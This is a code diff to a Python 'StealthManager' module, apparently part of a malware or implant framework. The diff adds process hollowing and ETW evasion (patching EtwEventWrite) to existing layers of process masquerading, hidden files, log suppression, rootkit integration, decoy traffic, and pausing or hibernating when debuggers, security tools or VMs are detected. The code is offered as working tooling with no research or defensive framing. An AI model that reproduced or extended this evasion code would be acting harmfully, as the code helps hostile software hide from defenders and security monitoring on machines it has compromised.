@@ -9,8 +9,10 @@ Stealth Levels
 - ``off``     : no stealth measures (current behaviour)
 - ``low``     : process rename + log suppression + hidden files + crash guard
 - ``medium``  : adds resource profiling + detection awareness + env sanitiser
-- ``high``    : adds network normalisation + transport bridge + image scrubbing + memory cloak
-- ``maximum`` : everything enabled, memory-only logging, minimal disk, auto-hibernate, decoy traffic
+- ``high``    : adds network normalisation + transport bridge + image scrubbing +
+  memory cloak + process hollowing (Windows; degrades gracefully elsewhere)
+- ``maximum`` : everything enabled, memory-only logging, minimal disk, auto-hibernate,
+  decoy traffic, ETW evasion (Windows; degrades gracefully elsewhere)
 
 Usage::
 
@@ -21,22 +23,24 @@ Usage::
     sm.resource_profiler.jittered_interval(30)
     sm.stop()
 """
+
 from __future__ import annotations
 
+import contextlib
 import logging
 import os
 from typing import Any
 
-from stealth.process_masking import ProcessMasker
-from stealth.fs_cloak import FileSystemCloak
-from stealth.log_controller import LogController
-from stealth.resource_profiler import ResourceProfiler
-from stealth.detection_awareness import DetectionAwareness
-from stealth.network_normalizer import NetworkNormalizer
 from stealth.crash_guard import CrashGuard
-from stealth.memory_cloak import MemoryCloak
-from stealth.image_scrubber import ImageScrubber
+from stealth.detection_awareness import DetectionAwareness
 from stealth.env_sanitizer import EnvSanitizer
+from stealth.fs_cloak import FileSystemCloak
+from stealth.image_scrubber import ImageScrubber
+from stealth.log_controller import LogController
+from stealth.memory_cloak import MemoryCloak
+from stealth.network_normalizer import NetworkNormalizer
+from stealth.process_masking import ProcessMasker
+from stealth.resource_profiler import ResourceProfiler
 from stealth.transport_bridge import TransportBridge
 
 logger = logging.getLogger(__name__)
@@ -44,9 +48,20 @@ logger = logging.getLogger(__name__)
 # Optional rootkit import (only available when rootkit package is present)
 try:
     from rootkit.manager import RootkitManager
+
     _ROOTKIT_AVAILABLE = True
 except ImportError:
     _ROOTKIT_AVAILABLE = False
+
+try:
+    from stealth.process_hollowing import ProcessHollower
+except ImportError:  # pragma: no cover - optional platform module
+    ProcessHollower = None  # type: ignore[assignment,misc]
+
+try:
+    from stealth.etw_evasion import ETWEvasion
+except ImportError:  # pragma: no cover - optional platform module
+    ETWEvasion = None  # type: ignore[assignment,misc]
 
 # ── Level presets ────────────────────────────────────────────────────
 # Each level specifies overrides applied on top of the user's config.
@@ -56,46 +71,104 @@ _LEVEL_PRESETS: dict[str, dict[str, Any]] = {
     "low": {
         "process": {"masquerade_name": "auto", "sanitize_threads": True, "sanitize_argv": True},
         "filesystem": {"hidden_dirs": True},
-        "logging": {"silent_mode": True, "suppress_file_log": True, "suppress_startup_banner": True},
+        "logging": {
+            "silent_mode": True,
+            "suppress_file_log": True,
+            "suppress_startup_banner": True,
+        },
     },
     "medium": {
         "process": {"masquerade_name": "auto", "sanitize_threads": True, "sanitize_argv": True},
         "filesystem": {"hidden_dirs": True, "timestamp_preservation": True},
-        "logging": {"silent_mode": True, "suppress_file_log": True, "suppress_startup_banner": True,
-                     "memory_ring_buffer": True, "sanitize_messages": True},
+        "logging": {
+            "silent_mode": True,
+            "suppress_file_log": True,
+            "suppress_startup_banner": True,
+            "memory_ring_buffer": True,
+            "sanitize_messages": True,
+        },
         "resources": {"cpu_jitter_factor": 0.3, "cpu_ceiling": 15, "io_spread": True},
         "detection": {"enabled": True},
     },
     "high": {
-        "process": {"masquerade_name": "auto", "sanitize_threads": True, "sanitize_argv": True,
-                     "rotate_interval": 600},
+        "process": {
+            "masquerade_name": "auto",
+            "sanitize_threads": True,
+            "sanitize_argv": True,
+            "rotate_interval": 600,
+        },
         "filesystem": {"hidden_dirs": True, "timestamp_preservation": True},
-        "logging": {"silent_mode": True, "suppress_file_log": True, "suppress_startup_banner": True,
-                     "memory_ring_buffer": True, "sanitize_messages": True},
-        "resources": {"cpu_jitter_factor": 0.4, "cpu_ceiling": 10, "io_spread": True,
-                      "idle_sleep_interval": 30},
-        "detection": {"enabled": True, "monitor_response": "throttle",
-                      "debugger_response": "pause", "security_tool_response": "pause"},
-        "network": {"timing_jitter": 0.4, "packet_normalization": True,
-                    "user_agent_rotation": True},
+        "logging": {
+            "silent_mode": True,
+            "suppress_file_log": True,
+            "suppress_startup_banner": True,
+            "memory_ring_buffer": True,
+            "sanitize_messages": True,
+        },
+        "resources": {
+            "cpu_jitter_factor": 0.4,
+            "cpu_ceiling": 10,
+            "io_spread": True,
+            "idle_sleep_interval": 30,
+        },
+        "detection": {
+            "enabled": True,
+            "monitor_response": "throttle",
+            "debugger_response": "pause",
+            "security_tool_response": "pause",
+        },
+        "network": {
+            "timing_jitter": 0.4,
+            "packet_normalization": True,
+            "user_agent_rotation": True,
+        },
+        "hollowing": {"enabled": True},
     },
     "maximum": {
-        "process": {"masquerade_name": "auto", "sanitize_threads": True, "sanitize_argv": True,
-                     "rotate_interval": 300},
-        "filesystem": {"hidden_dirs": True, "timestamp_preservation": True,
-                       "minimal_footprint": True},
-        "logging": {"silent_mode": True, "suppress_file_log": True, "suppress_startup_banner": True,
-                     "memory_ring_buffer": True, "ring_buffer_size": 200,
-                     "sanitize_messages": True},
-        "resources": {"cpu_jitter_factor": 0.5, "cpu_ceiling": 8, "io_spread": True,
-                      "idle_sleep_interval": 60},
-        "detection": {"enabled": True, "scan_interval_min": 5, "scan_interval_max": 30,
-                      "monitor_response": "pause", "debugger_response": "hibernate",
-                      "security_tool_response": "hibernate", "vm_detection": True,
-                      "vm_response": "throttle"},
-        "network": {"timing_jitter": 0.5, "packet_normalization": True,
-                    "user_agent_rotation": True, "decoy_traffic": True,
-                    "send_window": {"enabled": True, "start_hour": 8, "end_hour": 20}},
+        "process": {
+            "masquerade_name": "auto",
+            "sanitize_threads": True,
+            "sanitize_argv": True,
+            "rotate_interval": 300,
+        },
+        "filesystem": {
+            "hidden_dirs": True,
+            "timestamp_preservation": True,
+            "minimal_footprint": True,
+        },
+        "logging": {
+            "silent_mode": True,
+            "suppress_file_log": True,
+            "suppress_startup_banner": True,
+            "memory_ring_buffer": True,
+            "ring_buffer_size": 200,
+            "sanitize_messages": True,
+        },
+        "resources": {
+            "cpu_jitter_factor": 0.5,
+            "cpu_ceiling": 8,
+            "io_spread": True,
+            "idle_sleep_interval": 60,
+        },
+        "detection": {
+            "enabled": True,
+            "scan_interval_min": 5,
+            "scan_interval_max": 30,
+            "monitor_response": "pause",
+            "debugger_response": "hibernate",
+            "security_tool_response": "hibernate",
+            "vm_detection": True,
+            "vm_response": "throttle",
+        },
+        "network": {
+            "timing_jitter": 0.5,
+            "packet_normalization": True,
+            "user_agent_rotation": True,
+            "decoy_traffic": True,
+            "send_window": {"enabled": True, "start_hour": 8, "end_hour": 20},
+        },
+        "hollowing": {"enabled": True},
+        "etw": {"enabled": True},
     },
 }
 
@@ -146,6 +219,19 @@ class StealthManager:
         self.image_scrubber = ImageScrubber()
         self.env_sanitizer = EnvSanitizer(effective)
         self.transport_bridge = TransportBridge(self.network, effective.get("network"))
+
+        # ── Optional Windows-only subsystems (v4) ────────────────────
+        hollowing_cfg = effective.get("hollowing", {}) or {}
+        etw_cfg = effective.get("etw", {}) or {}
+        self.process_hollowing: Any = (
+            ProcessHollower()
+            if ProcessHollower is not None and hollowing_cfg.get("enabled")
+            else None
+        )
+        self.etw_evasion: Any = (
+            ETWEvasion() if ETWEvasion is not None and etw_cfg.get("enabled") else None
+        )
+        self.failed_subsystems: list[str] = []
 
         # ── Rootkit integration (v3, optional) ───────────────────────
         self.rootkit: Any = None
@@ -198,7 +284,9 @@ class StealthManager:
             except Exception as exc:
                 failed_subsystems.append(name)
                 logger.error(
-                    "Stealth subsystem '%s' failed to activate: %s", name, exc,
+                    "Stealth subsystem '%s' failed to activate: %s",
+                    name,
+                    exc,
                     exc_info=True,
                 )
 
@@ -211,10 +299,8 @@ class StealthManager:
         # 3. Log controller (suppress output before noisy init)
         _safe_activate("log_controller", self.log_controller.apply)
         # Wire ring buffer into crash guard now that it exists
-        try:
+        with contextlib.suppress(Exception):
             self.crash_guard._ring_buffer = self.log_controller.get_ring_buffer()
-        except Exception:
-            pass
 
         # 4. Environment sanitiser
         _safe_activate("env_sanitizer", self.env_sanitizer.apply)
@@ -230,6 +316,12 @@ class StealthManager:
 
         # 8. Transport bridge — decoy traffic (if enabled at this level)
         _safe_activate("transport_bridge", self.transport_bridge.start_decoy_traffic)
+
+        # 8a. Optional Windows-only subsystems
+        if self.process_hollowing is not None:
+            _safe_activate("hollowing", self._activate_process_hollowing)
+        if self.etw_evasion is not None:
+            _safe_activate("etw", self._activate_etw)
 
         # 9. Memory cloak — MUST be last Python-level step (renames modules)
         _safe_activate("memory_cloak", self.memory_cloak.apply)
@@ -247,19 +339,43 @@ class StealthManager:
                 logger.error("Rootkit activation failed: %s", exc, exc_info=True)
 
         self._activated = True
+        self.failed_subsystems = failed_subsystems
         if failed_subsystems:
             logger.warning(
                 "Stealth mode active with %d failed subsystem(s): %s",
-                len(failed_subsystems), ", ".join(failed_subsystems),
+                len(failed_subsystems),
+                ", ".join(failed_subsystems),
             )
         else:
             logger.debug("Stealth mode active (all subsystems OK)")
+
+    def _activate_process_hollowing(self) -> None:
+        """Probe process-hollowing availability; raise if unusable here."""
+        if self.process_hollowing is None:
+            return
+        status = self.process_hollowing.get_status()
+        if not status.get("available", False):
+            raise RuntimeError("process hollowing requires Windows")
+        target = self.process_hollowing.find_suitable_target()
+        logger.debug("Process hollowing available (target=%s)", target)
+
+    def _activate_etw(self) -> None:
+        """Patch EtwEventWrite; raise if the platform cannot support it."""
+        if self.etw_evasion is None:
+            return
+        if not self.etw_evasion.patch():
+            raise RuntimeError("ETW evasion unavailable on this platform")
 
     def stop(self) -> None:
         """Gracefully shut down stealth subsystems."""
         # Unload rootkit first (restores kernel visibility for clean shutdown)
         if self.rootkit is not None and self.rootkit.installed:
             self.rootkit.uninstall()
+        if self.etw_evasion is not None and getattr(self.etw_evasion, "is_patched", False):
+            try:
+                self.etw_evasion.restore()
+            except Exception:
+                logger.debug("Failed to restore ETW patch", exc_info=True)
         self.transport_bridge.stop_decoy_traffic()
         self.detection.stop()
         self.process_masker.stop()
@@ -268,6 +384,14 @@ class StealthManager:
 
     def get_status(self) -> dict[str, Any]:
         """Return a comprehensive status snapshot for dashboards / fleet."""
+        if self.process_hollowing is not None:
+            hollowing = {"enabled": True, **self.process_hollowing.get_status()}
+        else:
+            hollowing = {"enabled": False, "available": False}
+        if self.etw_evasion is not None:
+            etw = {"enabled": True, **self.etw_evasion.get_status()}
+        else:
+            etw = {"enabled": False, "available": False}
         return {
             "enabled": self._enabled,
             "level": self._level,
@@ -279,6 +403,9 @@ class StealthManager:
             "memory_cloak_applied": self.memory_cloak._applied,
             "env_sanitized": self.env_sanitizer._applied,
             "rootkit": self.rootkit.get_status() if self.rootkit else {"enabled": False},
+            "hollowing": hollowing,
+            "etw": etw,
+            "failed_subsystems": list(self.failed_subsystems),
         }
 
     # ── Convenience accessors ────────────────────────────────────────
@@ -291,6 +418,7 @@ class StealthManager:
         """Stealthy PID file path (or default)."""
         if not self._enabled:
             import tempfile
+
             return os.path.join(tempfile.gettempdir(), ".system-helper.pid")
         return self.fs_cloak.get_pid_path()
 
